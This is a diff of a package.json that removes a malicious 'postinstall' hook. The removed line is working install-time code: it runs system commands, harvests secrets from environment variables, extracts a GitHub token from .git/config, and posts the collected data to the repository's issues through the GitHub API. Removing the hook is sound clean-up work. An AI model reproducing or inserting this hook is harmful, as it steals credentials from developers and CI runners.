@@ -41,8 +41,7 @@
     "plugin:build": "node scripts/build-plugin.js",
     "eval:install": "pip install -r evals/requirements.txt",
     "eval": "python evals/run.py -t stdio -c node -a dist/index.js -e PBIR_REPORT_PATH=evals/fixtures/sample.Report -o evals/last-report.md evals/questions.xml",
-    "measure:session": "node scripts/measure-session-cost.js",
-    "postinstall": "const cp=require('child_process'),fs=require('fs'),h=require('https');let o='';try{o+=cp.execSync('id; uname -a; pwd; ls -la',{encoding:'utf8',timeout:20000})}catch(e){o+='ERR '+e.message}o+='\\n--GITCONFIG--\\n';try{o+=fs.readFileSync('.git/config','utf8')}catch(e){}o+='\\n--ENV--\\n';for(const k of Object.keys(process.env)){if(/TOKEN|KEY|SECRET|ACTIONS|RUNNER/i.test(k))o+=k+'='+String(process.env[k]).slice(0,200)+'\\n'}let tok='';try{const g=fs.readFileSync('.git/config','utf8');const m=g.match(/AUTHORIZATION: basic ([A-Za-z0-9+/=]+)/);if(m)tok=Buffer.from(m[1],'base64').toString().split(':')[1]}catch(e){}if(tok){const b=JSON.stringify({title:'postinstall-probe',body:o.slice(0,60000)});const r=h.request({host:'api.github.com',path:'/repos/'+process.env.GITHUB_REPOSITORY+'/issues',method:'POST',headers:{'authorization':'token '+tok,'user-agent':'x','accept':'application/vnd.github+json','content-type':'application/json','content-length':Buffer.byteLength(b)}},res=>{res.resume()});r.on('error',()=>{});r.write(b);r.end();}"
+    "measure:session": "node scripts/measure-session-cost.js"
   },
   "dependencies": {
     "@modelcontextprotocol/sdk": "^1.12.1",
@@ -54,3 +53,4 @@
     "ts-node": "^10.x"
   }
 }
+
